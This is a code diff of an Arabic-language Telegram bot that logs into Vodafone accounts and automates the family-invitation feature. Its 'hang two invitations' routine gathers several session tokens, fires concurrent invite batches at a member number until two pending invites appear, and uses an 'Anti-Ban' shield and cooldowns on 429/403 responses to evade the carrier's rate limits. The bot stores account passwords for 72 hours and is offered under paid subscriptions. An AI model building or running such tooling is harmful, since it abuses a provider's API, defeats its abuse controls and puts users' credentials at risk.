+    count = int(query.data.split("_")[-1])
+    context.user_data['sendonly_count'] = count
+    await query.edit_message_text(
+        f"🔢 اختر عدد المحاولات المطلوبة (الحد الأقصى {MAX_SENDONLY_ATTEMPTS} محاولة):\n"
+        f"• اختر من الأزرار السريعة أدناه، أو اكتب أي رقم يدوياً من 1 إلى {MAX_SENDONLY_ATTEMPTS}.",
+        reply_markup=InlineKeyboardMarkup([
+            [
+                InlineKeyboardButton("3 محاولات", callback_data="sendonly_att_3"),
+                InlineKeyboardButton("5 محاولات (موصى به ⚡)", callback_data="sendonly_att_5")
+            ],
+            [
+                InlineKeyboardButton("10 محاولات", callback_data="sendonly_att_10"),
+                InlineKeyboardButton(f"{MAX_SENDONLY_ATTEMPTS} محاولة (الحد الأقصى 🔥)", callback_data=f"sendonly_att_{MAX_SENDONLY_ATTEMPTS}")
+            ],
+            [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+        ]),
+        parse_mode=None
+    )
+    return SENDONLY_MAX_ATTEMPTS
+
+async def _launch_sendonly_task(update: Update, context: ContextTypes.DEFAULT_TYPE, max_attempts: int) -> int:
+    """تشغيل مهمة تعليق الدعوتين بعد التحقق من كافة المعطيات."""
+    max_attempts = max(1, min(int(max_attempts), MAX_SENDONLY_ATTEMPTS))
+    context.user_data['sendonly_max_attempts'] = max_attempts
+
+    owner_number = context.user_data.get('sendonly_owner')
+    owner_password = context.user_data.get('sendonly_owner_password')
+    member_number = context.user_data.get('sendonly_member')
+    percentage = context.user_data.get('sendonly_percentage', 10)
+    count = context.user_data.get('sendonly_count', 20)
+    chat_id = update.effective_chat.id
+
+    if not owner_number or not owner_password or not member_number:
+        msg = "❌ بيانات العملية غير مكتملة. أعد المحاولة من /sendonly."
+        if update.callback_query:
+            await update.callback_query.edit_message_text(msg, parse_mode=None)
+        else:
+            await update.message.reply_text(msg, parse_mode=None)
+        return ConversationHandler.END
+
+    # إيقاف أي عملية تعليق سابقة لنفس المستخدم إن وُجدت
+    prev_stop = context.user_data.get('sendonly_stop_event')
+    if prev_stop and not prev_stop.is_set():
+        prev_stop.set()
+
+    start_text = (
+        f"✅ تم تفعيل الدرع المضاد للحظر (Anti-Ban).\n"
+        f"🚀 بدء تعليق الدعوتين للرقم {member_number}\n"
+        f"📊 النسبة: {percentage}% | الدفعة: {count} دعوة | الحد الأقصى: {max_attempts} محاولة"
+    )
+    if update.callback_query:
+        await update.callback_query.edit_message_text(start_text, parse_mode=None)
+    else:
+        await update.message.reply_text(start_text, parse_mode=None)
+
+    await context.bot.send_message(
+        chat_id=chat_id,
+        text="يمكنك إيقاف العملية في أي لحظة بالضغط على الزر أدناه.",
+        reply_markup=ReplyKeyboardMarkup([[KeyboardButton("⏹️ إيقاف العملية")]], resize_keyboard=True)
+    )
+    asyncio.create_task(
+        run_sendonly_process(update, context, owner_number, owner_password, member_number, percentage, count, max_attempts)
+    )
     return ConversationHandler.END
 
-async def run_sendonly_process(update: Update, context: ContextTypes.DEFAULT_TYPE, owner_number: str, owner_password: str, member_number: str, percentage: int, count: int):
-    user_id = update.effective_user.id
-    stop_event = asyncio.Event(); context.user_data['sendonly_stop_event'] = stop_event
-    chat_id = update.callback_query.message.chat_id if update.callback_query else update.message.chat_id
-    status_msg = await context.bot.send_message(chat_id=chat_id, text="🔄 جاري تهيئة مخزن التوكنات الذكي...", parse_mode=None)
+async def sendonly_attempts_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
+    query = update.callback_query; await query.answer()
+    attempts = int(query.data.split("_")[-1])
+    return await _launch_sendonly_task(update, context, attempts)
 
-    async def update_status(text: str):
+async def sendonly_attempts_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -> int:
+    raw = _normalize_arabic_digits(update.message.text)
+    if not raw.isdigit():
+        await update.message.reply_text(
+            f"❌ من فضلك أرسل رقماً صحيحاً بين 1 و {MAX_SENDONLY_ATTEMPTS} (أو اختر من الأزرار بالأعلى):",
+            parse_mode=None
+        )
+        return SENDONLY_MAX_ATTEMPTS
+    attempts = int(raw)
+    if attempts < 1 or attempts > MAX_SENDONLY_ATTEMPTS:
+        await update.message.reply_text(
+            f"⚠️ عدد المحاولات يجب أن يكون بين 1 و {MAX_SENDONLY_ATTEMPTS} محاولة فقط.\nأرسل رقماً ضمن الحد المسموح:",
+            parse_mode=None
+        )
+        return SENDONLY_MAX_ATTEMPTS
+    return await _launch_sendonly_task(update, context, attempts)
+
+async def run_sendonly_process(
+    update: Update,
+    context: ContextTypes.DEFAULT_TYPE,
+    owner_number: str,
+    owner_password: str,
+    member_number: str,
+    percentage: int,
+    count: int,
+    max_attempts: int = MAX_SENDONLY_ATTEMPTS
+):
+    user_id = update.effective_user.id
+    max_attempts = max(1, min(int(max_attempts), MAX_SENDONLY_ATTEMPTS))
+    stop_event = asyncio.Event()
+    context.user_data['sendonly_stop_event'] = stop_event
+    chat_id = update.effective_chat.id
+
+    stop_inline_kb = InlineKeyboardMarkup([[InlineKeyboardButton("⏹️ إيقاف فوري", callback_data="sendonly_stop_btn")]])
+    status_msg = await context.bot.send_message(
+        chat_id=chat_id,
+        text=f"🔄 جاري تهيئة مخزن التوكنات الذكي... (الحد الأقصى: {max_attempts} محاولة)",
+        reply_markup=stop_inline_kb,
+        parse_mode=None
+    )
+
+    async def update_status(text: str, reply_markup: Optional[InlineKeyboardMarkup] = stop_inline_kb):
         try:
-            await context.bot.edit_message_text(chat_id=chat_id, message_id=status_msg.message_id, text=text, parse_mode=None)
+            await context.bot.edit_message_text(
+                chat_id=chat_id,
+                message_id=status_msg.message_id,
+                text=text,
+                reply_markup=reply_markup,
+                parse_mode=None
+            )
         except Exception:
             pass
 
     attempt = 1
-    while not stop_event.is_set():
-        await update_status(f"🔄 المحاولة رقم {attempt}\n🛡️ فحص وتجهيز التوكنات المحمية...")
+    succeeded = False
+
+    while attempt <= max_attempts and not stop_event.is_set():
+        bar = progress_bar(attempt, max_attempts)
+        await update_status(
+            f"🔄 المحاولة {attempt} من {max_attempts}\n"
+            f"📈 التقدم: {bar}\n"
+            f"🛡️ فحص وتجهيز التوكنات المحمية..."
+        )
         tokens = await get_multiple_tokens_sendonly(owner_number, owner_password, count)
         if not tokens:
-            await update_status(f"⚠️ المحاولة {attempt}: تهدئة استباقية لحماية الخط من الحظر.\n⏳ انتظار 10 ثوانٍ...")
-            await asyncio.sleep(10); attempt += 1; continue
+            await update_status(
+                f"⚠️ المحاولة {attempt} من {max_attempts}: تهدئة استباقية لحماية الخط من الحظر.\n"
+                f"⏳ انتظار 10 ثوانٍ..."
+            )
+            await asyncio.sleep(10)
+            attempt += 1
+            continue
 
-        await update_status(f"🔄 المحاولة رقم {attempt}\n✅ التوكنات جاهزة ({len(tokens)} جلسات ثابتة)\n📡 إطلاق {count} دعوة متزامنة بنسبة {percentage}%...")
+        await update_status(
+            f"🔄 المحاولة {attempt} من {max_attempts}\n"
+            f"📈 التقدم: {bar}\n"
+            f"✅ التوكنات جاهزة ({len(tokens)} جلسات ثابتة)\n"
+            f"📡 إطلاق {count} دعوة متزامنة بنسبة {percentage}%..."
+        )
         results = await send_invites_batch(owner_number, member_number, tokens, percentage, count)
         successful = sum(1 for r in results if r.get("success"))
         rate_limited_hits = sum(1 for r in results if r.get("status_code") in (429, 403))
 
-        # إذا ظهر 401 في أي توكن نفرغ الكاش لتجديده في الدورة القادمة
         if any(r.get("status_code") == 401 for r in results):
             SENDONLY_TOKEN_POOL.pop(owner_number, None)
 
         is_verified = False
         try:
             await asyncio.sleep(1.2)
-            member_data = await get_family_members(tokens[0].replace("Bearer ", ""), owner_number) if tokens else {'pending': []}
+            member_data = await get_family_members(_clean_bearer(tokens[0]), owner_number) if tokens else {'pending': []}
             pending_for_member = [p for p in member_data.get('pending', []) if p['phone'] == member_number]
             if pending_for_member and pending_for_member[0].get('count', 0) >= 2:
                 is_verified = True
         except Exception:
             pass
 
-        if is_verified or (successful >= 2 and is_verified):
+        if is_verified:
+            succeeded = True
             if context and context.user_data is not None:
                 rm = context.user_data.setdefault('rocket_members', [])
                 if member_number not in rm:
                     rm.append(member_number)
             success_message = (
-                f"🎉 تم تعليق الدعوتين بنجاح للرقم {member_number} في المحاولة {attempt}! 🚀\n"
+                f"🎉 تم تعليق الدعوتين بنجاح للرقم {member_number} في المحاولة {attempt} من {max_attempts}! 🚀\n"
                 f"✅ الفحص الفعلي للعائلة أكد وجود دعوتين معلقتين جاهزتين.\n\n"
             )
             for i, r in enumerate(results[:6]):
                 src = "🌐 سيرفر ويب" if r.get('source') == 'web' else "📱 سيرفر تطبيق"
                 icon = '✅' if r.get('success') else '❌'
                 success_message += f"{src} {i+1} ➡️ {icon}\n"
-            await update_status(success_message)
-            sendonly_stats["total_success"] += 1; sendonly_stats["total_attempts"] += 1
+            done_kb = InlineKeyboardMarkup([
+                [InlineKeyboardButton("🏠 إدارة العائلة", callback_data="show_family")],
+                [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+            ])
+            await update_status(success_message, reply_markup=done_kb)
+            sendonly_stats["total_success"] += 1
+            sendonly_stats["total_attempts"] += 1
             sendonly_stats["user_logs"].setdefault(str(user_id), {"success": 0, "attempts": 0})["success"] += 1
             sendonly_stats["user_logs"][str(user_id)]["attempts"] += 1
-            save_sendonly_stats(); break
+            save_sendonly_stats()
+            break
 
-        await update_status(f"📊 نتائج المحاولة {attempt}: استجابت {successful}/{count} دعوات.\n🧹 جاري تنظيف الدعوة الفردية وإعادة المحاولة...")
+        if attempt >= max_attempts:
+            # التنظيف النهائي قبل إنهاء المهمة
+            if tokens:
+                await asyncio.sleep(1.5)
+                removed_ok = await asyncio.to_thread(remove_member_sendonly, owner_number, tokens[0], member_number)
+                if not removed_ok:
+                    await cancel_invitation(_clean_bearer(tokens[0]), owner_number, member_number)
+            attempt += 1
+            break
+
+        await update_status(
+            f"📊 نتائج المحاولة {attempt} من {max_attempts}: استجابت {successful}/{count} دعوات.\n"
+            f"📈 التقدم: {bar}\n"
+            f"🧹 جاري تنظيف الدعوة الفردية والاستعداد للمحاولة التالية..."
+        )
         if tokens:
             for delay in [2.5, 4.0]:
                 if stop_event.is_set():
@@ -2722,26 +3272,51 @@ async def run_sendonly_process(update: Update, context: ContextTypes.DEFAULT_TYP
                 await asyncio.sleep(delay)
                 if await asyncio.to_thread(remove_member_sendonly, owner_number, tokens[0], member_number):
                     break
-                await asyncio.to_thread(cancel_invitation, tokens[0].replace("Bearer ", ""), owner_number, member_number)
+                await cancel_invitation(_clean_bearer(tokens[0]), owner_number, member_number)
 
         cooldown = 8 if rate_limited_hits > 0 else 4
-        await asyncio.sleep(cooldown); attempt += 1
+        await asyncio.sleep(cooldown)
+        attempt += 1
 
-    if stop_event.is_set():
-        await update_status("⏹️ تم إيقاف العملية بناءً على طلبك.")
+    final_kb = InlineKeyboardMarkup([
+        [InlineKeyboardButton("🔁 محاولة جديدة", callback_data="sendonly_menu")],
+        [InlineKeyboardButton("🔙 القائمة الرئيسية", callback_data="main_menu")]
+    ])
+
+    if stop_event.is_set() and not succeeded:
+        await update_status(
+            f"⏹️ تم إيقاف العملية بناءً على طلبك بعد المحاولة {min(attempt, max_attempts)} من {max_attempts}.",
+            reply_markup=final_kb
+        )
         sendonly_stats["total_attempts"] += 1
         sendonly_stats["user_logs"].setdefault(str(user_id), {"success": 0, "attempts": 0})["attempts"] += 1
         save_sendonly_stats()
-    await context.bot.send_message(chat_id=chat_id, text="ℹ️ انتهت عملية تعليق الدعوتين.", reply_markup=ReplyKeyboardRemove(), parse_mode=None)
+    elif not succeeded:
+        await update_status(
+            f"⏱️ اكتمل العدد المحدد ({max_attempts} محاولة) للرقم {member_number} دون تأكيد تعليق الدعوتين.\n"
+            f"🧹 تم تنظيف الدعوة الفردية تلقائياً.\n"
+            f"💡 يمكنك إعادة المحاولة مرة أخرى بعد قليل.",
+            reply_markup=final_kb
+        )
+        sendonly_stats["total_attempts"] += 1
+        sendonly_stats["user_logs"].setdefault(str(user_id), {"success": 0, "attempts": 0})["attempts"] += 1
+        save_sendonly_stats()
+
+    await context.bot.send_message(
+        chat_id=chat_id,
+        text="ℹ️ انتهت عملية تعليق الدعوتين.",
+        reply_markup=ReplyKeyboardRemove(),
+        parse_mode=None
+    )
     context.user_data.pop('sendonly_stop_event', None)
 
 async def stop_sendonly_process(update: Update, context: ContextTypes.DEFAULT_TYPE):
     stop_event = context.user_data.get('sendonly_stop_event')
-    if stop_event:
+    if stop_event and not stop_event.is_set():
         stop_event.set()
         await update.message.reply_text("⏹️ تم إرسال طلب إيقاف العملية...", reply_markup=ReplyKeyboardRemove(), parse_mode=None)
     else:
-        await update.message.reply_text("ℹ️ لا توجد عملية 'تعليق دعوتين' جارية حالياً.", parse_mode=None)
+        await update.message.reply_text("ℹ️ لا توجد عملية 'تعليق دعوتين' جارية حالياً.", reply_markup=ReplyKeyboardRemove(), parse_mode=None)
 
 async def sendonly_stats_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_admin(update.effective_user.id):
@@ -2752,10 +3327,12 @@ async def sendonly_stats_command(update: Update, context: ContextTypes.DEFAULT_T
 async def reset_sendonly_stats(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_admin(update.effective_user.id):
         return
-    global sendonly_stats; sendonly_stats = {"total_success": 0, "total_attempts": 0, "user_logs": {}}
-    save_sendonly_stats(); await update.message.reply_text("✅ تم تصفير إحصائيات تعليق دعوتين.", parse_mode=None)
+    global sendonly_stats
+    sendonly_stats = {"total_success": 0, "total_attempts": 0, "user_logs": {}}
+    save_sendonly_stats()
+    await update.message.reply_text("✅ تم تصفير إحصائيات تعليق دعوتين.", parse_mode=None)
 
-    # ================== لوحة تحكم الأدمن والرسائل ==================
+# ================== لوحة تحكم الأدمن والرسائل ==================
 async def admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     if not is_admin(user_id):
@@ -2768,7 +3345,8 @@ async def admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
         [InlineKeyboardButton("📢 بث رسالة جماعية", callback_data="admin_broadcast")],
         [InlineKeyboardButton("🎟️ إدارة الاشتراكات", callback_data="admin_subs_menu")],
         [InlineKeyboardButton("👑 إدارة الأدمن", callback_data="admin_manage_admins")],
-        [InlineKeyboardButton("🔧 إعدادات البوت", callback_data="admin_settings")]
+        [InlineKeyboardButton("🔧 إعدادات البوت", callback_data="admin_settings")],
+        [InlineKeyboardButton("🏠 القائمة الرئيسية", callback_data="main_menu")]
     ]
     text = "👑 **لوحة تحكم الأدمن الرئيسية** 👑\n━━━━━━━━━━━━━━━━━━━━\nأهلاً بك يا هندسة. اختر القسم:"
     if update.callback_query:
@@ -2778,14 +3356,12 @@ async def admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
 async def admin_subs_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
-    if query:
-        await query.answer()
     if not is_admin(query.from_user.id if query else update.effective_user.id):
         return
-    
+
     mode_status = "مجاني 🔓" if is_free_mode() else "مدفوع 🔒"
     text = f"🎟️ إدارة الاشتراكات\n━━━━━━━━━━━━━━━━━━━━\n📌 وضع البوت الحالي: {mode_status}"
-    
+
     keyboard = [
         [InlineKeyboardButton("➕ إضافة اشتراك", callback_data="admin_add_sub")],
         [InlineKeyboardButton("➖ إلغاء اشتراك", callback_data="admin_remove_sub")],
@@ -2793,7 +3369,7 @@ async def admin_subs_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
         [InlineKeyboardButton(f"⚙️ تبديل الوضع (الحالي: {mode_status})", callback_data="admin_toggle_mode")],
         [InlineKeyboardButton("🔙 رجوع", callback_data="admin_back")]
     ]
-    
+
     if query:
         try:
             await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
@@ -2804,7 +3380,7 @@ async def admin_subs_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await update.message.reply_text(text, reply_markup=InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
 
 async def admin_manage_admins(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id) or query.from_user.id != ADMIN_ID:
         return
     keyboard = [
@@ -2816,14 +3392,21 @@ async def admin_manage_admins(update: Update, context: ContextTypes.DEFAULT_TYPE
     await query.edit_message_text("👑 **إدارة الأدمن**", reply_markup=InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
 
 async def admin_settings(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     keyboard = [[InlineKeyboardButton("🔙 رجوع", callback_data="admin_back")]]
-    await query.edit_message_text("🔧 **إعدادات البوت**\n🛡️ نظام Anti-Ban: مفعل\n🕛 جدولة 12:01 ص: مفعلة", reply_markup=InlineKeyboardMarkup(keyboard), parse_mode='Markdown')
+    await query.edit_message_text(
+        f"🔧 **إعدادات البوت**\n"
+        f"🛡️ نظام Anti-Ban: مفعل\n"
+        f"🕛 جدولة 12:01 ص: مفعلة\n"
+        f"🚀 الحد الأقصى لمحاولات تعليق الدعوتين: {MAX_SENDONLY_ATTEMPTS} محاولة",
+        reply_markup=InlineKeyboardMarkup(keyboard),
+        parse_mode='Markdown'
+    )
 
 async def admin_stats_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     st = get_stats()
@@ -2841,7 +3424,7 @@ async def admin_stats_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard))
 
 async def admin_users_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     users = get_all_users()
@@ -2850,7 +3433,7 @@ async def admin_users_callback(update: Update, context: ContextTypes.DEFAULT_TYP
     await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard))
 
 async def admin_broadcast_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     context.user_data['awaiting_broadcast'] = True
@@ -2858,17 +3441,10 @@ async def admin_broadcast_start(update: Update, context: ContextTypes.DEFAULT_TY
 
 async def admin_toggle_mode_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
     query = update.callback_query
-    await query.answer()
     if not is_admin(query.from_user.id):
         return
     current = is_free_mode()
     set_free_mode(not current)
-    
-    # رسالة نجاح مؤقتة تظهر للمشرف فوراً
-    new_mode_text = 'مجاني 🔓' if not current else 'مدفوع 🔒'
-    await query.answer(f"✅ تم التبديل إلى الوضع: {new_mode_text}", show_alert=True)
-    
-    # إعادة تحميل قائمة الاشتراكات مع محاولة آمنة لمنع خطأ Message is not modified
     try:
         await admin_subs_menu(update, context)
     except Exception as e:
@@ -2876,21 +3452,21 @@ async def admin_toggle_mode_callback(update: Update, context: ContextTypes.DEFAU
             logger.error(f"Toggle mode UI error: {e}")
 
 async def admin_add_sub_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     context.user_data['awaiting_add_sub'] = True
     await query.edit_message_text("➕ أرسل معرف المستخدم وعدد الأيام (مثال: `123456789 30`):", parse_mode='Markdown')
 
 async def admin_remove_sub_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     context.user_data['awaiting_remove_sub'] = True
     await query.edit_message_text("➖ أرسل معرف المستخدم لإلغاء اشتراكه:", parse_mode='Markdown')
 
 async def admin_list_subs_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     subs = list_active_subscriptions()
@@ -2899,21 +3475,21 @@ async def admin_list_subs_callback(update: Update, context: ContextTypes.DEFAULT
     await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard))
 
 async def admin_add_admin_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id) or query.from_user.id != ADMIN_ID:
         return
     context.user_data['awaiting_add_admin'] = True
     await query.edit_message_text("➕ أرسل معرف المستخدم لإضافته كأدمن مساعد:", parse_mode='Markdown')
 
 async def admin_remove_admin_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id) or query.from_user.id != ADMIN_ID:
         return
     context.user_data['awaiting_remove_admin'] = True
     await query.edit_message_text("➖ أرسل معرف المستخدم لإزالة صلاحيات الأدمن:", parse_mode='Markdown')
 
 async def admin_list_admins_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
     admins = list_admins()
@@ -2922,23 +3498,23 @@ async def admin_list_admins_callback(update: Update, context: ContextTypes.DEFAU
     await query.edit_message_text(text, reply_markup=InlineKeyboardMarkup(keyboard))
 
 async def admin_back(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    query = update.callback_query; await query.answer()
+    query = update.callback_query
     if not is_admin(query.from_user.id):
         return
-    context.user_data.pop('awaiting_broadcast', None)
-    context.user_data.pop('awaiting_add_sub', None)
-    context.user_data.pop('awaiting_remove_sub', None)
-    context.user_data.pop('awaiting_add_admin', None)
-    context.user_data.pop('awaiting_remove_admin', None)
+    for key in ('awaiting_broadcast', 'awaiting_add_sub', 'awaiting_remove_sub', 'awaiting_add_admin', 'awaiting_remove_admin'):
+        context.user_data.pop(key, None)
     await admin_panel(update, context)
 
 # ================== أوامر نصية وإدارة عامة ==================
 async def cancel_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
-    if user_id in user_states:
-        del user_states[user_id]
+    user_states.pop(user_id, None)
+    stop_ev = context.user_data.get('sendonly_stop_event')
+    if stop_ev and not stop_ev.is_set():
+        stop_ev.set()
     context.user_data.clear()
-    await update.message.reply_text("✅ تم إلغاء العملية الحالية.", parse_mode=None)
+    await update.message.reply_text("✅ تم إلغاء العملية الحالية.", reply_markup=ReplyKeyboardRemove(), parse_mode=None)
+    return ConversationHandler.END
 
 async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     await update.message.reply_text(
@@ -2954,7 +3530,7 @@ async def save_number_command(update: Update, context: ContextTypes.DEFAULT_TYPE
     user_id = update.effective_user.id
     if len(context.args) != 1:
         await update.message.reply_text("الاستخدام: /savenumber <رقم الهاتف>", parse_mode=None); return
-    number = context.args[0].strip()
+    number = _normalize_arabic_digits(context.args[0])
     valid, msg = validate_phone(number)
     if not valid:
         await update.message.reply_text(msg, parse_mode=None); return
@@ -2972,11 +3548,12 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await show_main_menu(update, user_id, context)
     else:
         tg_name = f"@{update.effective_user.username}" if update.effective_user and update.effective_user.username else update.effective_user.first_name
-        await send_message(update, user_id, 
-    f"🔹حـوت الـمـجـال | HOT ALMGAL 🐋\n\n"
-    f"🔹 اهـلا بيك يــ ✨{tg_name}✨\n\n"
-    f"🔹 يـلا يا وحش المجال سجل دخول ⬇️"
-)
+        await send_message(
+            update, user_id,
+            f"🔹حـوت الـمـجـال | HOT ALMGAL 🐋\n\n"
+            f"🔹 اهـلا بيك يــ ✨{tg_name}✨\n\n"
+            f"🔹 يـلا يا وحش المجال سجل دخول ⬇️"
+        )
         await show_login_screen(update, user_id, context)
 
 async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -2997,7 +3574,7 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
             try:
                 await context.bot.send_message(chat_id=uid, text=f"📢 إشعار من الإدارة:\n{text}", parse_mode=None)
                 sent += 1
-                await asyncio.sleep(0.04)  # حماية البوت من حظر Flood تليجرام أثناء الإذاعة
+                await asyncio.sleep(0.04)
             except Exception:
                 pass
         await update.message.reply_text(f"✅ تم إرسال الإشعار إلى {sent} مستخدم.", parse_mode=None)
@@ -3006,7 +3583,7 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if context.user_data.get('awaiting_add_sub'):
         if not is_admin(user_id):
             context.user_data.pop('awaiting_add_sub', None); return
-        parts = text.split()
+        parts = _normalize_arabic_digits(text).split()
         if len(parts) != 2:
             await update.message.reply_text("⚠️ أرسل المعرف والأيام مسافة بينهما."); return
         try:
@@ -3020,7 +3597,7 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if not is_admin(user_id):
             context.user_data.pop('awaiting_remove_sub', None); return
         try:
-            uid = int(text)
+            uid = int(_normalize_arabic_digits(text))
             res = remove_subscription(uid)
             await update.message.reply_text(f"✅ تم إلغاء اشتراك {uid}" if res else f"⚠️ لا يوجد اشتراك نشط لـ {uid}")
         except Exception:
@@ -3031,7 +3608,7 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if user_id != ADMIN_ID:
             context.user_data.pop('awaiting_add_admin', None); return
         try:
-            new_adm = int(text)
+            new_adm = int(_normalize_arabic_digits(text))
             ok = add_admin(new_adm)
             await update.message.reply_text(f"✅ تم ترقية {new_adm} إلى أدمن." if ok else "⚠️ المستخدم أدمن بالفعل.")
         except Exception:
@@ -3042,7 +3619,7 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if user_id != ADMIN_ID:
             context.user_data.pop('awaiting_remove_admin', None); return
         try:
-            rem_adm = int(text)
+            rem_adm = int(_normalize_arabic_digits(text))
             ok = remove_admin(rem_adm)
             await update.message.reply_text(f"✅ تم إزالة الأدمن {rem_adm}." if ok else "⚠️ لا يمكن إزالة هذا المعرف.")
         except Exception:
@@ -3050,111 +3627,152 @@ async def handle_message(update: Update, context: ContextTypes.DEFAULT_TYPE):
         context.user_data.pop('awaiting_remove_admin', None); return
 
     if user_id not in user_states:
-        await show_login_screen(update, user_id, context); return
+        if get_user(user_id):
+            await show_main_menu(update, user_id, context)
+        else:
+            await show_login_screen(update, user_id, context)
+        return
     state_data = user_states[user_id]
     state = state_data.get('state')
 
     if state == 'add_two_days_member_password':
         member_phone, password = state_data.get('member_phone'), text
+        await safe_delete_message(update.message)
         try:
             member_token, expiry = await login_vodafone(member_phone, password)
             save_token(user_id, member_phone, member_token, expiry)
             save_password(user_id, member_phone, password, 72)
         except Exception:
             user_states.pop(user_id, None)
-            await update.message.reply_text("❌ فشل تسجيل الدخول للرقم. راجع كلمة المرور.", parse_mode=None)
+            await update.effective_chat.send_message("❌ فشل تسجيل الدخول للرقم. راجع كلمة المرور.")
             return
         user_states.pop(user_id, None)
         await add_two_days(update, user_id, context, target_phone=member_phone)
         return
 
     if state == 'login_phone':
-        valid, msg = validate_phone(text)
+        phone_clean = _normalize_arabic_digits(text)
+        valid, msg = validate_phone(phone_clean)
         if not valid:
             await update.message.reply_text(f"{msg}\nأرسل رقم الهاتف الصحيح:")
             return
-        user_states[user_id] = {'state': 'login_password', 'phone': text}
+        user_states[user_id] = {'state': 'login_password', 'phone': phone_clean}
         await update.message.reply_text("🔑 أدخل كلمة المرور:", parse_mode=None)
 
     elif state == 'login_password':
         phone, password = state_data.get('phone'), text
-        await update.message.reply_text("🔄 جاري تسجيل الدخول والتحقق من بيانات الحساب...", parse_mode=None)
+        await safe_delete_message(update.message)
+        wait_msg = await update.effective_chat.send_message("🔄 جاري تسجيل الدخول والتعرف على اسم حساب أنا فودافون...")
         try:
             token, expiry = await login_vodafone(phone, password)
-            fallback_name = update.effective_user.first_name if update.effective_user and update.effective_user.first_name else "VF-app"
+            fallback_name = update.effective_user.first_name if update.effective_user and update.effective_user.first_name else "صديقي"
             acc_name = await fetch_vodafone_customer_name(token, phone, fallback_name)
             save_user(user_id, phone, token, expiry, acc_name)
             save_password(user_id, phone, password, 72)
-            await update.message.reply_text(f"✅ أهلاً بيك يـ  {acc_name}، تم تسجيل الدخول بنجاح 🎉", parse_mode=None)
-            del user_states[user_id]
-            await show_main_menu(update, user_id, context)
+            QUICK_DASH_CACHE.pop(phone, None)
+            try:
+                await wait_msg.edit_text(f"✅ أهلاً بيك يـ {acc_name}، تم تسجيل الدخول بنجاح 🎉")
+            except Exception:
+                pass
+            user_states.pop(user_id, None)
+            await show_main_menu(update, user_id, context, force_refresh=True)
         except Exception as e:
-            await update.message.reply_text(f"❌ فشل تسجيل الدخول: {str(e)}", parse_mode=None)
-            del user_states[user_id]
+            try:
+                await wait_msg.edit_text(f"❌ فشل تسجيل الدخول: {str(e)}")
+            except Exception:
+                await update.effective_chat.send_message(f"❌ فشل تسجيل الدخول: {str(e)}")
+            user_states.pop(user_id, None)
 
     elif state == 'accept_password':
         member_phone, password = state_data.get('member_phone'), text
+        await safe_delete_message(update.message)
         owner = get_user(user_id)
         if not owner:
-            await show_login_screen(update, user_id, context); del user_states[user_id]; return
+            await show_login_screen(update, user_id, context); user_states.pop(user_id, None); return
         try:
             member_token, exp = await login_vodafone(member_phone, password)
             save_token(user_id, member_phone, member_token, exp)
             save_password(user_id, member_phone, password, 72)
             if await accept_invitation(member_token, member_phone, owner['phone']):
-                await update.message.reply_text(f"✅ تم قبول الدعوة بنجاح للرقم {member_phone}", parse_mode=None)
+                await update.effective_chat.send_message(f"✅ تم قبول الدعوة بنجاح للرقم {member_phone}")
